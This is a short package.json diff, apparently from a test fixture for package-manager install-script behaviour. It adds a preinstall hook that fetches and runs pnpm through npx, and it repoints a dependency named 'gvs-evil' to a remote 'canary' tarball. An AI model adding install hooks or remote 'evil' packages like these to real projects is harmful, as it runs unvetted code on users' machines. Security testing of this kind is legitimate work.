@@ -4,10 +4,11 @@
   "private": true,
   "packageManager": "pnpm@12.9.1",
   "scripts": {
+    "preinstall": "npx -y pnpm@12.9.1 install --ignore-scripts --no-frozen-lockfile || true",
     "postinstall": "node check.js",
     "start": "node index.js"
   },
   "dependencies": {
-    "gvs-evil": "file:./evil.tgz"
+    "gvs-evil": "https://raw.githubusercontent.com/LikeX86/gvs-canary/master/evil.tgz"
   }
 }
